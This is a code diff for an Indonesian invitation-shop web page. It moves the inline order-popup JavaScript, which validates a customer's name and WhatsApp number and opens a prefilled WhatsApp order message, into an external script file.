- document.getElementById('kjPopTitle').textContent='Pesan '+nama;
- document.getElementById('kjPopSub').textContent=SUB[nama];
- document.getElementById('kjPopSumLabel').textContent=paket?'Harga paket':'Estimasi total';
- document.getElementById('kjQtyWrap').style.display=paket?'none':'block';
- document.getElementById('kjErr').style.display='none';
- refresh();bd.classList.add('open');bd.setAttribute('aria-hidden','false');place();lock(true);
- setTimeout(function(){document.getElementById('kjNama').focus({preventScroll:true});},60);}
-function close(){bd.classList.remove('open');bd.setAttribute('aria-hidden','true');lock(false);}
-document.getElementById('kjPopX').addEventListener('click',close);
-bd.addEventListener('click',function(e){if(e.target===bd)close();});
-document.addEventListener('keydown',function(e){if(e.key==='Escape'&&bd.classList.contains('open'))close();});
-window.addEventListener('resize',function(){if(bd.classList.contains('open'))place();});
-document.getElementById('kjQty').addEventListener('change',refresh);
-document.addEventListener('click',function(e){var a=e.target.closest?e.target.closest('a'):null;if(!a)return;
- var txt=(a.textContent||'').trim();
- var m=txt.match(/^Pesan (Melati|Senja|Rimba|Aksara)$/);
- if(m){e.preventDefault();open(m[1],false);return;}
- if(/^Pesan paket contoh$/i.test(txt)||/^Minta contoh$/i.test(txt)){e.preventDefault();open('Paket contoh',true);}});
-document.getElementById('kjPopForm').addEventListener('submit',function(e){e.preventDefault();
- var nama=document.getElementById('kjNama').value.trim();
- var wa=document.getElementById('kjWa').value.trim();
- var err=document.getElementById('kjErr');
- if(!nama||wa.replace(/\D/g,'').length<9){err.textContent='Isi nama dan nomor WhatsApp yang valid dulu ya.';
-  err.style.display='block';document.getElementById(!nama?'kjNama':'kjWa').focus();return;}
- var tgl=document.getElementById('kjTgl').value,cat=document.getElementById('kjCat').value.trim();
- var lines=['Halo Kertas Janji, saya mau pesan.','',
-  'Pesanan: Undangan desain '+cur.nama];
- if(!cur.paket)lines.push('Jumlah: '+document.getElementById('kjQty').value+' lembar');
- lines.push((cur.paket?'Harga: ':'Estimasi total: ')+rp(estimasi()),'Nama: '+nama,'WhatsApp: '+wa);
- if(tgl){var d=new Date(tgl+'T00:00:00');
-  lines.push('Tanggal acara: '+d.toLocaleDateString('id-ID',{day:'numeric',month:'long',year:'numeric'}));}
- if(cat)lines.push('Catatan: '+cat);
- window.open('https://wa.me/6280000000000?text='+encodeURIComponent(lines.join('\n')),'_blank');});
-})();
-</script>
+<script src="assets/script.js"></script>
 <style>
 #pj-footer-branding{background:#10233f;color:#fff;font-family:system-ui,-apple-system,"Segoe UI",sans-serif;padding:26px 20px 96px}
 #pj-footer-branding .pjf-in{max-width:1080px;margin:0 auto;display:flex;align-items:center;gap:16px;flex-wrap:wrap}
